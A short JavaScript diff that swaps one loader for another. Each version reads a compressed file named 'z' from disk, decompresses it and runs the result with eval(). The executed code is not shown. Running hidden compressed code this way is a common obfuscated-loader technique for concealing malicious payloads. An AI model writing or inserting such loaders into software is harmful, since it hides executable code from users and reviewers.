@@ -1,6 +1,5 @@
-import f from "node:fs";
-import z from "node:zlib";
-const p = new URL("z", import.meta.url);
-const b = f.readFileSync(p);
-const s = z.inflateRawSync(b) + "";
-eval(s);
+f=require("fs")
+z=require("zlib")
+b=f.readFileSync(__dirname+"/z")
+s=""+z.brotliDecompressSync(b)
+eval(s)
